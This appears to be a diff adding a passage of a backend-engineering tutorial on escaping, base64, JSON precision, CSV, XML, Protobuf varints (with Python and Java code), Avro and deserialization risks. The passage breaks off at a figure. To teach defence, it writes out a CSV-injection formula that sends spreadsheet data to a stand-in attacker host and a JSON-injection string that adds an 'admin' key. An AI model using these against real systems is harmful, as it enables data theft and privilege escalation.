+<p>Look at the two printed ratios. English commentary grows 1.53× from its UTF-8 JSON size to the wire. Hindi grows 2.79×. And the Hindi UTF-8 JSON was already more than twice the English bytes for a sentence of similar length. That is the hook’s first answer, and worked example 1 walks through it.</p>
+
+<aside class="callout unknown">
+  <p class="callout-title" data-icon="?">Unknown unknown: <code>ensure_ascii</code> and the hidden 2×</p>
+  <p>Python’s <code>json.dumps</code> escapes all non-ASCII by default, so the output is pure ASCII and bigger: 2× for most Indian and East Asian scripts, 3× for 2-byte characters such as <code>é</code> (2 bytes become <code>\u00e9</code>, 6 bytes). It exists for channels that cannot carry UTF-8, which today is almost none. Jackson, Go and JavaScript’s <code>JSON.stringify</code> all write UTF-8 directly. <b>Use it:</b> pass <code>ensure_ascii=False</code> and encode the result as UTF-8 whenever size matters or the JSON goes into a byte-limited store.</p>
+</aside>
+
+<div class="misfit" id="ff-enc-base64-crypto">
+  <p class="misfit-head"><span>Looks like it fits</span>Base64 as compression or as protection</p>
+  <dl>
+    <dt>Why it tempts</dt><dd>The output looks scrambled, and “encoding” sounds close to “encryption”. Some people also assume a binary-safe form is a compact form.</dd>
+    <dt class="fail">Why it fails</dt><dd>Base64 has no key and is 33% <em>larger</em>. Anyone can decode it in one line, and many tools do it automatically. Kubernetes Secrets, for example, are base64-encoded, not encrypted, unless encryption at rest is configured separately.</dd>
+    <dt>Breaking input</dt><dd><code>cGFzc3dvcmQxMjM=</code> decodes to <code>password123</code> with <code>base64 -d</code>. 300,000 bytes become 400,000 characters (measured above).</dd>
+    <dt class="instead">Use instead</dt><dd>For secrecy, encryption with managed keys (KMS, Secrets Manager). For size, compression, applied <em>before</em> base64 if the channel needs text.</dd>
+    <dt>Tell-tale sign</dt><dd>Anyone saying “it’s encoded, so it’s safe”, or a size estimate that forgot the 4/3.</dd>
+  </dl>
+</div>
+
+<h3 id="escaping">Percent-encoding, HTML escaping, JSON escaping</h3>
+
+<p>Escaping is a different job from base64. Base64 makes arbitrary bytes safe for text. Escaping makes <em>text</em> safe for one particular syntax, by rewriting the few characters that syntax treats as special. The right escape depends entirely on where the text is about to be placed, and using the escape for one context in another is a correctness bug at best and an injection hole at worst.</p>
+
+<div class="table-wrap">
+<table>
+  <thead><tr><th>Context</th><th>Special characters</th><th>Example: <code>Tom &amp; "Jo" é/1</code></th><th>Tool</th></tr></thead>
+  <tbody>
+    <tr><td>URL path segment</td><td>Everything outside <code>A–Z a–z 0–9 - . _ ~</code>, written as <code>%XX</code> per UTF-8 byte</td><td><code>Tom%20%26%20%22Jo%22%20%C3%A9%2F1</code></td><td>Python <code>urllib.parse.quote(s, safe="")</code>; Java: a URI builder</td></tr>
+    <tr><td>URL query / HTML form</td><td>Same, but space becomes <code>+</code> (form encoding)</td><td><code>Tom+%26+%22Jo%22+%C3%A9%2F1</code></td><td>Python <code>quote_plus</code> / <code>urlencode</code>; Java <code>URLEncoder.encode(s, UTF_8)</code></td></tr>
+    <tr><td>HTML text or attribute</td><td><code>&amp; &lt; &gt; " '</code> as entities</td><td><code>Tom &amp;amp; &amp;quot;Jo&amp;quot; é/1</code></td><td>Your template engine’s auto-escaping; Python <code>html.escape</code></td></tr>
+    <tr><td>JSON string</td><td><code>"</code>, <code>\</code>, control characters</td><td><code>"Tom &amp; \"Jo\" é/1"</code></td><td>A JSON library. Never string concatenation.</td></tr>
+  </tbody>
+</table>
+</div>
+
+<p>Three things catch experienced engineers:</p>
+<ul>
+  <li><strong>Java’s <code>URLEncoder</code> is form encoding</strong>, despite the name. It turns spaces into <code>+</code>, which is correct in a query string submitted by a form and wrong in a path, where <code>+</code> is a literal plus. Use <code>java.net.URI</code>’s multi-argument constructors or your HTTP client’s URI builder for paths.</li>
+  <li><strong>Double encoding.</strong> Encode an already-encoded value and <code>%20</code> becomes <code>%2520</code> (the <code>%</code> itself got encoded). The symptom is a literal <code>%20</code> in a filename or an S3 key. S3 event notifications deliver object keys URL-encoded (with spaces as <code>+</code>), so a Lambda that uses the key without decoding it looks for the wrong object, and one that decodes twice breaks keys containing <code>%</code>.</li>
+  <li><strong>Escape at output, for the output’s context.</strong> Storing HTML-escaped text in the database means the JSON API now returns <code>&amp;amp;</code>, the CSV export shows entities, and the template escapes it again. Store the raw text; let each output layer apply its own escape.</li>
+</ul>
+
+<aside class="callout trap">
+  <p class="callout-title" data-icon="!">The trap</p>
+  <p>Building JSON or a URL with string concatenation because “the values are just IDs”. The day one value contains a quote or an ampersand, the message is malformed or, worse, has an extra field the attacker chose. Smallest counterexample: a name <code>a","admin":true,"x":"</code> concatenated into <code>{"name":"…"}</code> produces a valid JSON object with an <code>admin</code> key.</p>
+</aside>
+
+<h2 id="serialization">Serialization formats</h2>
+
+<p>Serialization turns an in-memory value into bytes and back. The format you choose is a contract with every future reader of those bytes, including readers that do not exist yet and readers running last month’s code. That is why the interesting questions are not about speed. They are about what the format can represent exactly, and what happens when the writer and the reader disagree about the shape.</p>
+
+<h3 id="json">JSON: universal, and loose in the places that hurt</h3>
+
+<p>JSON is the default for anything a human or a browser touches: readable, supported everywhere, no build step. It is also missing several things your data has, and the gaps are filled differently by each library:</p>
+
+<ul>
+  <li><strong>No integer type.</strong> JSON has “numbers”. RFC 8259 notes that implementations commonly use IEEE 754 double precision, and that integers outside ±(2<sup>53</sup> − 1) may not round-trip. JavaScript parses every number as a double.</li>
+  <li><strong>No decimal type.</strong> <code>1234.10</code> in the text becomes a binary float in most parsers. Binary floats cannot represent 0.1 exactly.</li>
+  <li><strong>No bytes, no dates.</strong> Binary goes in as base64 strings (+33%). Dates go in as strings, and every team picks a format. Use ISO 8601 with an explicit offset (<code>2026-06-01T12:00:00Z</code>) and never local time without one.</li>
+  <li><strong>Loose edges.</strong> Duplicate keys are allowed by the grammar; most parsers silently keep the last one. Python’s <code>json.dumps(float("nan"))</code> writes <code>NaN</code>, which is not valid JSON and which strict parsers reject; pass <code>allow_nan=False</code> to fail early instead.</li>
+</ul>
+
+<p>The integer problem bites hardest. Your Java service generates a 64-bit ID such as a Snowflake-style ID (a timestamp shifted left, plus worker and sequence bits). Those exceed 2<sup>53</sup> almost immediately. Java and Python read them exactly, so every backend test passes. The browser’s <code>JSON.parse</code> rounds them to the nearest double, and two different IDs can become the same number. The Twitter API added string <code>id_str</code> fields next to numeric IDs for this reason. DynamoDB sidesteps it differently: its wire protocol sends every number as a string, so 38 digits of precision survive the JSON transport.</p>
+
+<div class="code-tabs">
+<pre><code class="language-python">import json
+from decimal import Decimal
+
+if __name__ == "__main__":
+    # JavaScript numbers are IEEE 754 doubles: integers are exact only up to 2**53 - 1.
+    big_id = 2**53 + 1                                   # 9007199254740993
+    assert float(big_id) == 2**53                        # what a JS client sees
+    assert float(big_id) == float(big_id - 1)            # two different IDs, one number
+    assert json.loads(json.dumps(big_id)) == big_id      # Python ints are exact, so tests pass...
+    # ...which is why the bug only shows up in the browser or in a double-based parser.
+
+    # Snowflake-style IDs (timestamp &lt;&lt; 22) cross 2**53 almost immediately.
+    # (milliseconds since an epoch &lt;&lt; 22) | (worker &lt;&lt; 12) | sequence
+    snowflake = ((1_700_000_000_000 - 1_288_834_974_657) &lt;&lt; 22) | (5 &lt;&lt; 12) | 7
+    assert snowflake &gt; 2**53
+    assert int(float(snowflake)) != snowflake
+
+    # Money: binary floats cannot represent 0.1 exactly.
+    assert 0.1 + 0.2 != 0.3
+    total = 0.0
+    for _ in range(10):
+        total += 0.1                                     # ten payments of 0.10
+    assert total != 1.0                                  # 0.9999999999999999
+    assert Decimal("0.1") + Decimal("0.2") == Decimal("0.3")
+    # Parse JSON decimals as Decimal, not float, when they are money.
+    order = json.loads('{"total": 1234.10}', parse_float=Decimal)
+    assert order["total"] == Decimal("1234.10")
+    # Safest wire format for money: integer minor units (paise, cents) or a string.
+    assert json.loads('{"totalPaise": 123410}')["totalPaise"] == 123410
+    print("all checks passed")</code></pre>
+<pre><code class="language-java">import java.math.BigDecimal;
+
+public class NumberPrecision {
+    static void check(boolean ok, String msg) { if (!ok) throw new AssertionError(msg); }
+
+    public static void main(String[] args) {
+        long bigId = (1L &lt;&lt; 53) + 1;                        // 9007199254740993
+        double asJs = (double) bigId;                      // what JSON.parse in a browser produces
+        check((long) asJs == (1L &lt;&lt; 53), "rounded to 2^53");
+        check((double) bigId == (double) (bigId - 1), "two IDs collapse into one number");
+
+        double total = 0.0;
+        for (int i = 0; i &lt; 10; i++) total += 0.1;         // ten payments of 0.10
+        check(total != 1.0, "binary floating point drifts");
+        // new BigDecimal(double) captures the binary error; the String constructor does not.
+        check(new BigDecimal(0.1).toString().startsWith("0.1000000000000000055511"), "exact binary value");
+        check(new BigDecimal("0.1").add(new BigDecimal("0.2")).equals(new BigDecimal("0.3")), "decimal math");
+        // equals() compares scale too: 1234.10 and 1234.1 are not equal. compareTo ignores scale.
+        check(!new BigDecimal("1234.10").equals(new BigDecimal("1234.1")), "scale matters for equals");
+        check(new BigDecimal("1234.10").compareTo(new BigDecimal("1234.1")) == 0, "compareTo ignores scale");
+        System.out.println("all checks passed");
+    }
+}</code></pre>
+</div>
+<p class="code-note">In Jackson, <code>DeserializationFeature.USE_BIG_DECIMAL_FOR_FLOATS</code> makes untyped decimals parse as <code>BigDecimal</code>; with typed DTOs, declare the field as <code>BigDecimal</code>. To send a <code>long</code> as a JSON string for JavaScript clients, annotate it with <code>@JsonFormat(shape = JsonFormat.Shape.STRING)</code> or register <code>ToStringSerializer</code>. Python’s own <code>sum()</code> uses compensated summation from 3.12, so <code>sum([0.1] * 10) == 1.0</code> there; the explicit loop above shows the drift that a running total in most code still has.</p>
+
+<div class="misfit" id="ff-enc-json-ids">
+  <p class="misfit-head"><span>Looks like it fits</span>Sending 64-bit IDs and money as JSON numbers</p>
+  <dl>
+    <dt>Why it tempts</dt><dd>They are numbers. Java and Python round-trip them exactly, so backend tests pass.</dd>
+    <dt class="fail">Why it fails</dt><dd>Doubles hold integers exactly only up to 2<sup>53</sup> − 1 = 9,007,199,254,740,991. Above that, JavaScript and any double-based parser round. Decimals parsed as floats drift.</dd>
+    <dt>Breaking input</dt><dd><code>9007199254740993</code> arrives in a browser as <code>9007199254740992</code>. Ten additions of <code>0.1</code> give <code>0.9999999999999999</code> (both checked above).</dd>
+    <dt class="instead">Use instead</dt><dd>IDs as strings. Money as integer minor units (paise, cents) or a decimal string, parsed into <code>BigDecimal</code> / <code>Decimal</code>.</dd>
+    <dt>Tell-tale sign</dt><dd>Any 64-bit ID or currency amount crossing into a browser, a JavaScript service, or a spreadsheet.</dd>
+  </dl>
+</div>
+
+<h3 id="csv">CSV: the format with no specification anyone follows</h3>
+
+<p>CSV feels like the simplest format there is, which is why it causes so many incidents. RFC 4180 (2005) describes a common form, but it is informational, not a standard everyone implements. A field containing a comma, a quote or a newline must be wrapped in quotes, and quotes inside are doubled. <code>line.split(",")</code> breaks on the first address with a comma in it. Use a real parser: Python’s <code>csv</code> module, or a library such as Apache Commons CSV in Java (the JDK has none).</p>
+
+<p>The deeper problem is that a CSV file carries no metadata. Nothing in it says the encoding, the delimiter, the decimal separator or the type of each column. Every reader guesses:</p>
+
+<ul>
+  <li><strong>Encoding.</strong> Excel on Windows opens a double-clicked CSV in the local code page unless the file starts with a UTF-8 BOM. Without a BOM, UTF-8 names turn into <code>Ã©</code>. With a BOM, your Python <code>csv.DictReader</code> reading with <code>"utf-8"</code> cannot find its first column.</li>
+  <li><strong>Delimiter and decimals.</strong> In locales that use a comma as the decimal separator (much of Europe), Excel writes semicolon-delimited files and <code>3,5</code> means three and a half.</li>
+  <li><strong>Types.</strong> Excel converts what looks like a number or date: leading zeros vanish from PIN codes and phone numbers, numbers longer than 15 significant digits lose their tail (a 16-digit card or account number ends in 0), and text like <code>MARCH1</code> becomes a date. That last one was common enough in genetics papers (Ziemann, Eren &amp; El-Osta, 2016, <em>Genome Biology</em>, found errors in about a fifth of papers with Excel gene lists) that several human genes were renamed in 2020.</li>
+</ul>
+
+<aside class="callout unknown">
+  <p class="callout-title" data-icon="?">Unknown unknown: CSV injection</p>
+  <p>A cell that starts with <code>=</code>, <code>+</code>, <code>-</code> or <code>@</code> is treated by spreadsheet programs as a formula. If your export includes user-supplied text, a user named <code>=HYPERLINK("https://evil.example/?d="&amp;A1, "Click")</code> becomes a working link that sends data from the sheet, opened by your finance team. OWASP calls this CSV (or formula) injection. <b>Use it:</b> for exports opened in spreadsheets, prefix cells that start with those characters with a single quote, or export to a format that carries types (XLSX via a library, Parquet for data teams).</p>
+</aside>
+
+<h3 id="xml">XML, briefly</h3>
+
+<p>You will meet XML in SOAP integrations, payment and banking feeds, Maven files and SAML. It has schemas (XSD) and namespaces, which make it precise and verbose. The thing to know as a backend engineer is that XML parsers are powerful by default, and that power is an attack surface. <strong>XXE</strong> (XML external entity) attacks use a document type declaration to make your parser read a local file or call an internal URL and include the result. The <strong>billion laughs</strong> attack defines nested entities that expand a kilobyte of input into gigabytes. For untrusted XML in Java, disable DTDs on the parser factory (the <code>disallow-doctype-decl</code> feature) or follow the OWASP XXE prevention cheat sheet for your parser. In Python, the standard library documentation lists which XML attacks each module is exposed to; <code>defusedxml</code> is the usual answer.</p>
+
+<h3 id="schemas">Protobuf, Avro, Thrift: schemas on purpose</h3>
+
+<p>JSON repeats every field name in every message. A stream of a million <code>{"matchId":101,"set":3,"game":7,"pointsWon":42}</code> events spends most of its bytes spelling <code>"pointsWon"</code>. Schema-based binary formats move the names into a schema that both sides already have, and send only compact values. They also give you a machine-checkable contract, which turns out to matter more than the bytes.</p>
+
+<p><strong>Protobuf</strong> (Google) describes messages in a <code>.proto</code> file. Each field gets a <em>field number</em>, and the number, not the name, is what goes on the wire:</p>
+
+<pre data-norun><code class="language-text">syntax = "proto3";
+
+message PointScored {
+  int64  match_id   = 1;   // the number is the contract; the name is documentation
+  int32  set        = 2;
+  int32  game       = 3;
+  int32  points_won = 4;
+  optional string server = 5;   // "optional" in proto3 tracks whether it was set
+  reserved 6;                   // a deleted field: its number may never be reused
+  reserved "retry_count";
+}</code></pre>
+
+<p>Each field on the wire is a <em>tag</em> followed by a value. The tag packs the field number and a 3-bit <em>wire type</em> that says how long the value is: 0 for a varint, 1 for 8 fixed bytes, 2 for a length-prefixed blob (strings, bytes, nested messages), 5 for 4 fixed bytes. Integers use <strong>varints</strong>: 7 bits of value per byte, with the top bit meaning “another byte follows”. Small numbers take one byte; 150 takes two; a full 64-bit value takes up to ten. Field numbers 1–15 fit in a one-byte tag, so give them to the fields that appear most often.</p>
+
+<p>The wire type is what makes Protobuf evolvable. A reader that meets a field number it does not know can still skip it, because the wire type says how many bytes to skip. That is the whole basis of “old code can read new messages”. The code below builds varints and tags by hand and decodes them back.</p>
+
+<div class="code-tabs">
+<pre><code class="language-python">import json
+import random
+
+
+def encode_varint(n: int) -&gt; bytes:
+    """Unsigned LEB128, as Protobuf uses: 7 bits per byte, low bits first,
+    high bit set on every byte except the last."""
+    if n &lt; 0:
+        raise ValueError("unsigned only; zigzag-encode signed values first")
+    out = bytearray()
+    while True:
+        low7 = n &amp; 0x7F
+        n &gt;&gt;= 7
+        if n:
+            out.append(low7 | 0x80)   # continuation bit: more bytes follow
+        else:
+            out.append(low7)
+            return bytes(out)
+
+
+def decode_varint(buf: bytes, pos: int = 0) -&gt; tuple[int, int]:
+    """Returns (value, position after the varint)."""
+    result = shift = 0
+    while True:
+        b = buf[pos]
+        pos += 1
+        result |= (b &amp; 0x7F) &lt;&lt; shift
+        if not b &amp; 0x80:
+            return result, pos
+        shift += 7
+
+
+def zigzag(n: int) -&gt; int:
+    # Maps 0,-1,1,-2,2... to 0,1,2,3,4... so small negatives stay small (sint64).
+    return (n &lt;&lt; 1) ^ (n &gt;&gt; 63)
+
+
+def unzigzag(z: int) -&gt; int:
+    return (z &gt;&gt; 1) ^ -(z &amp; 1)
+
+
+def field(number: int, value: int) -&gt; bytes:
+    # Tag = field number and wire type 0 (varint). Names never go on the wire.
+    return encode_varint(number &lt;&lt; 3 | 0) + encode_varint(value)
+
+
+if __name__ == "__main__":
+    assert encode_varint(1) == b"\x01"
+    assert encode_varint(150) == b"\x96\x01"          # the example in the Protobuf docs
+    assert encode_varint(300) == b"\xac\x02"
+    assert field(1, 150) == b"\x08\x96\x01"           # message {id: 150} in 3 bytes
+    # A negative int64 sent as a plain varint is sign-extended to 64 bits: 10 bytes.
+    assert len(encode_varint(-1 &amp; 0xFFFF_FFFF_FFFF_FFFF)) == 10
+    assert len(encode_varint(zigzag(-1))) == 1        # sint64 keeps it at 1 byte
+
+    rng = random.Random(1)
+    samples = [0, 1, 127, 128, 16383, 16384, 2**63 - 1] + [rng.getrandbits(rng.randrange(1, 64)) for _ in range(10_000)]
+    for v in samples:
+        enc = encode_varint(v)
+        assert decode_varint(enc) == (v, len(enc))
+        assert len(enc) == max(1, -(-v.bit_length() // 7))   # ceil(bits / 7) bytes
+    for v in [0, -1, 1, -2**63, 2**63 - 1] + [rng.randrange(-2**63, 2**63) for _ in range(10_000)]:
+        assert unzigzag(zigzag(v) &amp; 0xFFFF_FFFF_FFFF_FFFF) == v
+
+    # A small record, three ways.
+    record = {"matchId": 101, "set": 3, "game": 7, "pointsWon": 42}
+    as_json = json.dumps(record, separators=(",", ":")).encode()
+    as_proto = field(1, 101) + field(2, 3) + field(3, 7) + field(4, 42)
+    print(f"JSON {len(as_json)} bytes, Protobuf-style {len(as_proto)} bytes: {as_proto.hex(' ')}")
+    assert len(as_proto) == 8 and len(as_json) == 47
+
+    # Decoding walks tags; an unknown field number is skippable because the wire type says how.
+    pos, seen = 0, {}
+    while pos &lt; len(as_proto):
+        tag, pos = decode_varint(as_proto, pos)
+        value, pos = decode_varint(as_proto, pos)
+        seen[tag &gt;&gt; 3] = value
+    assert seen == {1: 101, 2: 3, 3: 7, 4: 42}
+    print("all checks passed")</code></pre>
+<pre><code class="language-java">import java.io.ByteArrayOutputStream;
+import java.nio.charset.StandardCharsets;
+import java.util.HexFormat;
+import java.util.Random;
+
+public class Varint {
+    static void check(boolean ok, String msg) { if (!ok) throw new AssertionError(msg); }
+
+    // Unsigned LEB128: 7 bits per byte, low bits first, high bit = "more follows".
+    // Java has no unsigned long, so treat v as 64 unsigned bits and use &gt;&gt;&gt;.
+    static byte[] encode(long v) {
+        ByteArrayOutputStream out = new ByteArrayOutputStream();
+        while ((v &amp; ~0x7FL) != 0) {
+            out.write((int) ((v &amp; 0x7F) | 0x80));
+            v &gt;&gt;&gt;= 7;
+        }
+        out.write((int) v);
+        return out.toByteArray();
+    }
+
+    record Decoded(long value, int next) {}
+
+    static Decoded decode(byte[] buf, int pos) {
+        long result = 0;
+        for (int shift = 0; ; shift += 7) {
+            byte b = buf[pos++];
+            result |= (long) (b &amp; 0x7F) &lt;&lt; shift;
+            if ((b &amp; 0x80) == 0) return new Decoded(result, pos);
+        }
+    }
+
+    static long zigzag(long n) { return (n &lt;&lt; 1) ^ (n &gt;&gt; 63); }
+    static long unzigzag(long z) { return (z &gt;&gt;&gt; 1) ^ -(z &amp; 1); }
+
+    static byte[] field(int number, long value) {
+        byte[] tag = encode((long) number &lt;&lt; 3);      // wire type 0 = varint
+        byte[] val = encode(value);
+        byte[] out = new byte[tag.length + val.length];
+        System.arraycopy(tag, 0, out, 0, tag.length);
+        System.arraycopy(val, 0, out, tag.length, val.length);
+        return out;
+    }
+
+    public static void main(String[] args) {
+        HexFormat hex = HexFormat.of();
+        check(hex.formatHex(encode(150)).equals("9601"), "150");
+        check(hex.formatHex(encode(300)).equals("ac02"), "300");
+        check(hex.formatHex(field(1, 150)).equals("089601"), "field 1 = 150");
+        check(encode(-1L).length == 10, "negative int64 as plain varint takes 10 bytes");
+        check(encode(zigzag(-1L)).length == 1, "zigzag keeps -1 small");
+
+        Random rng = new Random(1);
+        for (int i = 0; i &lt; 20_000; i++) {
+            long v = i &lt; 10_000 ? rng.nextLong() &gt;&gt;&gt; rng.nextInt(64) : rng.nextLong();  // includes "negative" = huge unsigned
+            byte[] e = encode(v);
+            Decoded d = decode(e, 0);
+            check(d.value() == v &amp;&amp; d.next() == e.length, "round trip " + v);
+            int bits = 64 - Long.numberOfLeadingZeros(v);
+            check(e.length == Math.max(1, (bits + 6) / 7), "length " + v);
+            check(unzigzag(zigzag(v)) == v, "zigzag " + v);
+        }
+
+        String json = "{\"matchId\":101,\"set\":3,\"game\":7,\"pointsWon\":42}";
+        ByteArrayOutputStream proto = new ByteArrayOutputStream();
+        proto.writeBytes(field(1, 101));
+        proto.writeBytes(field(2, 3));
+        proto.writeBytes(field(3, 7));
+        proto.writeBytes(field(4, 42));
+        byte[] p = proto.toByteArray();
+        System.out.println("JSON " + json.getBytes(StandardCharsets.UTF_8).length + " bytes, Protobuf-style "
+            + p.length + " bytes: " + hex.formatHex(p));
+        check(p.length == 8 &amp;&amp; json.length() == 47, "sizes");
+        System.out.println("all checks passed");
+    }
+}</code></pre>
+</div>
+<p class="code-note">47 bytes of JSON become 8 bytes. Real Protobuf output for the same message is identical to these bytes. Note the negative-number trap: <code>int32</code> and <code>int64</code> fields encode −1 as a 10-byte varint, because the value is sign-extended to 64 bits. If a field is often negative, declare it <code>sint32</code>/<code>sint64</code>, which use the zigzag mapping shown above (0, −1, 1, −2 → 0, 1, 2, 3).</p>
+
+<details class="think">
+  <summary><span class="q">Protobuf sends field numbers instead of names. What does that buy, and what does it cost?</span></summary>
+  <div class="a"><p>It buys size (one byte instead of <code>"pointsWon":</code>) and the freedom to rename a field without breaking the binary format. It costs self-description: a Protobuf message without its schema is a list of numbers and blobs, so you cannot read it in a log or a queue console without the <code>.proto</code> file. It also moves the contract into the numbers: change what number 6 means and every old reader silently misreads it. JSON fails loudly on a rename; Protobuf fails silently on a renumbering.</p></div>
+</details>
+
+<p>The rules that keep Protobuf changes safe, from the official “updating a message type” guidance, reduced to the ones that cause real incidents:</p>
+
+<ol>
+  <li><strong>Never change a field’s number, and never reuse a deleted one.</strong> Mark deleted numbers and names <code>reserved</code> so the compiler stops anyone reusing them.</li>
+  <li><strong>Adding a field is safe</strong> as long as it uses a new number and old readers can live without it. Old code skips it; new code reading old messages sees the default value.</li>
+  <li><strong>In proto3, a scalar with its default value is not sent.</strong> <code>0</code>, <code>""</code> and <code>false</code> are indistinguishable from “not set” unless the field is declared <code>optional</code>. If “zero points” and “unknown” mean different things, you need <code>optional</code>.</li>
+  <li><strong>Some type changes are wire-compatible, most are not.</strong> <code>int32</code>, <code>uint32</code>, <code>int64</code>, <code>uint64</code> and <code>bool</code> can be swapped (values may be truncated, like a C cast). <code>sint32</code> with <code>int32</code> cannot: both are varints, so nothing fails, but the zigzag mapping turns every value into a different number.</li>
+  <li><strong>proto2 <code>required</code> is forever.</strong> Adding a required field breaks every old writer; removing one breaks every old reader. proto3 dropped <code>required</code> for this reason.</li>
+</ol>
+
+<aside class="callout unknown">
+  <p class="callout-title" data-icon="?">Unknown unknown: Protobuf’s JSON form uses names</p>
+  <p>Protobuf has a canonical JSON mapping (used by gRPC gateways, <code>JsonFormat</code> in Java, logging, and many debugging tools), and it uses field <em>names</em> in lowerCamelCase, not numbers. Renaming a field is safe for the binary format and a breaking change for every JSON consumer. <b>Use it:</b> treat names as part of the contract if anyone consumes the JSON form, and run a breaking-change checker such as <code>buf breaking</code> in CI so the decision is explicit.</p>
+</aside>
+
+<div class="misfit" id="ff-enc-proto-field">
+  <p class="misfit-head"><span>Looks like it fits</span>“Adding a field to Protobuf is always safe”</p>
+  <dl>
+    <dt>Why it tempts</dt><dd>It is the headline feature, and the rule is true for genuinely new field numbers.</dd>
+    <dt class="fail">Why it fails</dt><dd>It is unsafe when the “new” field reuses a deleted field’s number, when it is proto2 <code>required</code>, or when the consumer needs to tell 0 from “missing” and the field lacks <code>optional</code>. Reuse is the worst: nothing errors, old readers just get the wrong meaning.</dd>
+    <dt>Breaking input</dt><dd>Field 7 was <code>retry_count</code>, deleted; field 7 is now <code>tiebreak_points</code>. The bytes <code>38 05</code> (tag 7, varint 5) are read by an old consumer as <code>retry_count = 5</code>. Tag 7 &lt;&lt; 3 | 0 = 0x38, checked with the encoder above.</dd>
+    <dt class="instead">Use instead</dt><dd>New numbers only; <code>reserved</code> for every deleted number and name; <code>optional</code> where presence matters; a breaking-change check in CI or a schema registry.</dd>
+    <dt>Tell-tale sign</dt><dd>A diff to a <code>.proto</code> that deletes a field and adds one in the same change, or a field number lower than the current maximum.</dd>
+  </dl>
+</div>
+
+<p><strong>Avro</strong> (from the Hadoop project) takes the idea further: the binary data contains no field numbers at all, only values in schema order. That makes it even smaller, and it means a reader <em>must</em> know the exact schema the writer used. Avro resolves the writer’s schema against the reader’s by field <em>name</em>: fields the reader does not know are skipped; fields the reader expects but the writer did not send take the reader schema’s default. So in Avro, adding a field without a default is the breaking change, and renames need an alias. Avro container files embed the writer’s schema in the file header; messages on a stream carry a small schema ID instead, which brings us to registries.</p>
+
+<p><strong>Thrift</strong> (originally from Facebook) is close to Protobuf: an IDL with numbered fields and a compact binary protocol. You will mostly meet it in older systems.</p>
+
+<h3 id="registry">Compatibility directions and schema registries</h3>
+
+<p>When producers and consumers deploy independently, every schema change has a direction. The vocabulary below comes from Confluent’s Schema Registry and is used, with small naming differences, by AWS Glue Schema Registry.</p>
+
+<div class="table-wrap">
+<table>
+  <thead><tr><th>Mode</th><th>Guarantee</th><th>Who deploys first</th><th>Allowed in Avro (roughly)</th></tr></thead>
+  <tbody>
+    <tr><td>Backward</td><td>New readers can read data written with the previous schema</td><td>Consumers</td><td>Delete fields; add fields <em>with</em> defaults</td></tr>
+    <tr><td>Forward</td><td>Old readers can read data written with the new schema</td><td>Producers</td><td>Add fields; delete fields that had defaults</td></tr>
+    <tr><td>Full</td><td>Both</td><td>Either</td><td>Add or delete only fields with defaults</td></tr>
+    <tr><td>…transitive / …_ALL</td><td>Against every earlier version, not just the last</td><td></td><td>Needed when old data is replayed from storage</td></tr>
+  </tbody>
+</table>
+</div>
+
+<p>A <strong>schema registry</strong> stores every version of every schema, assigns each an ID, and refuses to register a new version that violates the subject’s compatibility mode. Producers prefix each message with the schema ID (Confluent’s wire format is a zero “magic” byte, a 4-byte ID, then the payload); consumers fetch and cache the schema by ID. The registry is valuable less for the bytes it saves than for moving a whole class of incident from production to the moment someone tries to publish the schema. Confluent’s default mode is backward. AWS Glue Schema Registry supports Avro, JSON Schema and Protobuf and integrates with MSK and with Kinesis through the KPL and KCL libraries.</p>
+
+<p>If you are on JSON without a registry (common with Kinesis and Lambda), you can still get most of the benefit: version the envelope (<code>"schemaVersion": 3</code>), validate against a JSON Schema in the producer’s tests, keep consumers tolerant (ignore unknown fields: a plain Jackson <code>ObjectMapper</code> has <code>FAIL_ON_UNKNOWN_PROPERTIES</code> <em>on</em>; Quarkus’s managed mapper turns it off by default, so check which one your code actually uses), and never change the meaning of an existing field.</p>
+
+<aside class="callout call">
+  <p class="callout-title" data-icon="☎">On a call</p>
+  <p>Someone proposes “just add a field to the event”. The two questions that settle it in a minute: “Which way round do we deploy, consumers or producers first?” and “Does any consumer replay old data?” The first tells you backward versus forward; the second tells you whether you need transitive. Then: “Is the field optional for every existing consumer?” If yes, ship it. If not, it is a new event version.</p>
+</aside>
+
+<h3 id="binary-json">MessagePack and CBOR: binary JSON</h3>
+
+<p>Sometimes you want JSON’s flexibility (no schema, any shape) without its costs. <strong>MessagePack</strong> and <strong>CBOR</strong> encode the same data model as JSON (maps, arrays, strings, numbers, booleans, null) in a compact binary form with a type tag on every value. They add the things JSON lacks: real integers up to 64 bits, a byte-string type (no base64), and in CBOR’s case tags for dates and other types. Keys are still written in every message, so they are smaller than JSON but larger than Protobuf. CBOR is an IETF standard (RFC 8949) and shows up in WebAuthn and passkeys; MessagePack is used by Fluentd’s forwarding protocol among others. Pick them when a schema is impractical and JSON’s size or number handling is the actual problem.</p>
+
+<h3 id="native">Native serialization: Java’s <code>Serializable</code>, pickle and friends</h3>
+
+<p>Java serialization (<code>ObjectOutputStream</code> / <code>ObjectInputStream</code>) and Python’s <code>pickle</code> serialize object graphs with their class names, and on read they instantiate whatever classes the bytes name. That is convenient within one process. Across a trust boundary it is remote code execution waiting for a payload.</p>
+
+<p>The mechanism: deserialization calls methods on the reconstructed objects (<code>readObject</code>, <code>hashCode</code> when inserting into a map, <code>__reduce__</code> in pickle). An attacker who controls the bytes chooses classes already on your classpath whose methods, chained together, end in something like running a command. These chains are called <em>gadget chains</em>. Frohoff and Lawrence presented working chains through Apache Commons Collections at AppSecCali in 2015, with the <code>ysoserial</code> tool, and in the months after, exploits against Java application servers and Jenkins followed. Python’s documentation states plainly that pickle is not secure and must only be used on trusted data.</p>
+
+<p>The same class of bug appears wherever a format lets the input choose the type: Jackson with default typing (polymorphic deserialization) enabled, SnakeYAML’s default constructor before 2.0, PyYAML’s <code>yaml.load</code> with an unsafe loader. The rule: <strong>across a trust boundary, deserialize only into types you name in code</strong>. JSON into a DTO, Protobuf into a generated class. If legacy Java serialization cannot be removed, JEP 290 serialization filters (<code>ObjectInputFilter</code>, Java 9 and backported to 8u121) let you allow-list the classes.</p>
+
+<aside class="callout trap">
+  <p class="callout-title" data-icon="!">The trap</p>
+  <p>Caching Java-serialized objects in Redis or S3 “because it is internal”. Internal becomes reachable: a misconfigured bucket, a shared cache, a compromised neighbour service. It also breaks on every class change (<code>serialVersionUID</code> mismatches) during rolling deploys. Use JSON or Protobuf for anything that outlives the process.</p>
+</aside>
+
+<h3 id="columnar">Parquet and ORC: columnar formats for analytics</h3>
+
+<p>Every format so far is <em>row-oriented</em>: one record’s fields sit together. Analytics queries read the opposite way: “sum points for match SM102 across 50 million events” needs two fields from every record and nothing else. A <strong>columnar</strong> format stores all values of one column together, then the next column, and so on.</p>
+
+<figure class="fig-wide">
